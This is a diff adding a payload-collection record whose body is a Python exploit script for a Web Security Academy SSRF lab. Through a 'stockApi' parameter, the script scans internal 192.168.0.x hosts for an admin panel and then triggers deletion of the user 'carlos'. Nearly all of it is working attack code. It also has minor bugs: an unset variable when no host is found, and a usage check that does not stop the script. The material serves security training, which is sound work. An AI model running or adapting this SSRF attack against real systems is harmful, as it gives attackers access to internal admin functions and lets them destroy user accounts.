@@ -1,0 +1,19 @@
+id: wsa/ssrf/lab-02/ssrf_lab_02.py
+title: ssrf_lab_02.py
+category: Payloads
+tool: null
+vuln_class: Ssrf
+tags:
+- wsa
+- ssrf
+- python
+source_repo: Web-Security-Academy-Series
+source_path: ssrf/lab-02/ssrf_lab_02.py
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/ssrf/lab-02/ssrf_lab_02.py
+source_license: GPL-3.0-or-later
+upstream_hash: ca6174cc0223a6ec90365121ccbcffe4f2aa88ad9943d7045924e96439a32006
+ingest_hash: 18e77286b839afff1aabf929c3f9fadd05931de46111a48b0b75901e245f8a65
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "# ssrf_lab_02.py\n\n```python\n#!/usr/bin/env python3\n\nimport requests\nimport sys\nimport urllib3\nurllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)\n\nproxies = {'http': 'http://127.0.0.1:8080', 'https': 'http://127.0.0.1:8080'}\n\ndef check_admin_hostname(url):\n    check_stock_path = \"/product/stock\"\n    admin_hostname = ''\n    for i in range(1,256):\n        hostname = 'http://192.168.0.%s:8080/admin' %i\n        params = {'stockApi': hostname}\n        r = requests.post(url + check_stock_path, data=params, verify=False, proxies=proxies)\n        if r.status_code == 200:\n            admin_ip_address = '192.168.0.%s' %i\n            break\n    \n    if admin_ip_address == '':\n        print(\"(-) Could not find admin hostname.\")\n    return admin_ip_address\n\ndef delete_user(url, admin_ip_address):\n    delete_user_url_ssrf_payload = 'http://%s:8080/admin/delete?username=carlos' % admin_ip_address\n    check_stock_path = '/product/stock'\n    params = {'stockApi': delete_user_url_ssrf_payload}\n    r = requests.post(url + check_stock_path, data=params, verify=False, proxies=proxies)\n\n    # Check if user was deleted\n    check_admin_url_ssrf_payload = 'http://%s:8080/admin' % admin_ip_address\n    params2 = {'stockApi': check_admin_url_ssrf_payload}\n    r = requests.post(url + check_stock_path, data=params2, verify=False, proxies=proxies)\n    if 'User deleted successfully' in r.text:\n        print(\"(+) Successfully deleted Carlos user\")\n    else:\n        print(\"(-) Exploit was unsuccessful.\")\n\n\ndef main():\n    if len(sys.argv) !=2:\n        print(\"(+) Usage: %s <url>\" % sys.argv[0])\n        print(\"(+) Example: %s www.example.com\" % sys.argv[0])\n\n    url = sys.argv[1]\n    print(\"(+) Finding admin hostname...\")\n    admin_ip_address = check_admin_hostname(url)\n    print (\"(+) Found the admin ip address: %s\" % admin_ip_address)\n    print(\"(+) Deleting Carlos user...\")\n    delete_user(url, admin_ip_address)\n\nif __name__ == \"__main__\":\n    main()\n```"
